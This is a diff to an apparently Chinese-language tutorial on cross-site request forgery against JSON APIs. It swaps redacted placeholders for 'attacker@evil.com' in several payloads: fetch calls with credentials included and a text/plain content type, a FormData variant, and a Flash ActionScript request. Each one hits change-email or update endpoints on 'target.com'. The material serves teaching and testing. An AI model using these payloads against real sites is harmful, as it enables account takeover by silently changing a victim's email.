@@ -45,7 +45,7 @@ fetch("http://target.com/api/change-email", {
   method: "POST",
   credentials: "include",
   headers: {"Content-Type": "text/plain"},
-  body: JSON.stringify({email: "<EMAIL-REDACTED>"})
+  body: JSON.stringify({email: "attacker@evil.com"})
 });
 </script>
 ```
@@ -130,7 +130,7 @@ fetch("http://target.com/api/update", {
   method: "POST",
   credentials: "include",
   headers: {"Content-Type": "text/plain"},
-  body: JSON.stringify({email: "<EMAIL-REDACTED>"})
+  body: JSON.stringify({email: "attacker@evil.com"})
 });
 </script>
 ```
@@ -193,7 +193,7 @@ application/x-www-form-urlencoded; charset=UTF-8` — 参数与载荷内容 _val
 > 使用FormData发送
 ```
 let formData = new FormData();
-formData.append("data", JSON.stringify({email: "<EMAIL-REDACTED>"}));
+formData.append("data", JSON.stringify({email: "attacker@evil.com"}));
 fetch(url, {method: "POST", body: formData, credentials: "include"});
 ```
 **语法解析：**
@@ -761,7 +761,7 @@ package {
 req.requestHeaders.push(
   new URLRequestHeader("Content-Type", "application/json")
 );
-req.data = JSON.stringify({email: "<EMAIL-REDACTED>"});
+req.data = JSON.stringify({email: "attacker@evil.com"});
 ```
 **语法解析：**
 - `Content-Type` — 内容类型头 _header_
